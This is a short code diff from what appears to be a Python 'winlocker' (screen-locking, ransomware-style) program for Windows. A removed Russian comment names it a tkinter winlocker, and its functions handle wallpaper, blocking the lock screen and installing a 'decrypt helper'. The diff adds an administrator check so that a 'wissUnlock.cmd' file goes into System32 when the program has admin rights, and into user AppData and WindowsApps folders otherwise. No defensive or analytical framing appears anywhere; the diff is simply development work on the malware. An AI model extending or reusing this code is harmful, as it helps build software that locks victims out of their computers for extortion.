@@ -173,8 +173,13 @@ def _wallpaper():
         pass
 
 def _lock_screen_block():
-    # ОТКЛЮЧЕНО: LockWorkStation перекрывает tkinter-винлокер
     pass
+
+def _is_admin() -> bool:
+    try:
+        return ctypes.windll.shell32.IsUserAnAdmin() != 0
+    except Exception:
+        return False
 
 def _install_decrypt_helper() -> Path | None:
     try:
@@ -261,9 +266,10 @@ pause
 exit /b 0
 """
 
-    system32 = Path(os.getenv("WINDIR", "C:\\Windows")) / "System32"
-    targets = [
-        system32 / "wissUnlock.cmd",
+    targets = []
+    if _is_admin():
+        targets.append(Path(os.getenv("WINDIR", "C:\\Windows")) / "System32" / "wissUnlock.cmd")
+    targets += [
         Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "WindowsApps" / "wissUnlock.cmd",
         Path(os.getenv("APPDATA", str(Path.home()))) / "wissUnlock.cmd",
         work_dir / "wissUnlock.cmd",
